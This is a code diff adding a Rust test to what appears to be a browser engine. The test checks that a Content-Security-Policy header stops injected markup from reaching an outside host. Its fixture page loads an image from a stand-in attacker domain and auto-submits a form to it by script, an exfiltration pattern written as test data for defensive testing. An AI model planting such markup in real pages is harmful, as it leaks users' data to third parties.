@@ -1312,3 +1312,35 @@ fn a_textarea_is_as_tall_as_its_rows_whatever_its_padding() {
     let log = scripted(page, &[], Duration::from_millis(300));
     assert!(log.iter().any(|l| l == "42,82"), "{log:#?}");
 }
+
+const LEAKING_PAGE: &str = "<body><img src='https://evil.example/leak.png'>\
+    <form action='https://evil.example/take'></form>\
+    <script>setTimeout(() => document.querySelector('form').requestSubmit(), 50)</script>";
+
+fn asked_elsewhere(headers: &[(&str, &str)]) -> Vec<String> {
+    let mut tab = Tab::new(fonts(), Instant::now());
+    tab.command(Command::Open {
+        url: "https://example.com/".into(),
+        fresh: false,
+    });
+    let started = Instant::now();
+    let mut asked = Vec::new();
+    while started.elapsed() < Duration::from_millis(300) {
+        for request in tab.take_requests() {
+            if request.url.contains("evil") {
+                asked.push(request.url.clone());
+            }
+            tab.reply(answer_with(request.id, &request.url, headers, LEAKING_PAGE));
+        }
+        tab.advance(Instant::now());
+        std::thread::sleep(Duration::from_millis(2));
+    }
+    asked
+}
+
+#[test]
+fn a_content_security_policy_keeps_injected_markup_from_sending_data_away() {
+    let rules = [("Content-Security-Policy", "img-src 'self'; form-action 'self'")];
+    assert!(!asked_elsewhere(&[]).is_empty());
+    assert_eq!(asked_elsewhere(&rules), Vec::<String>::new());
+}
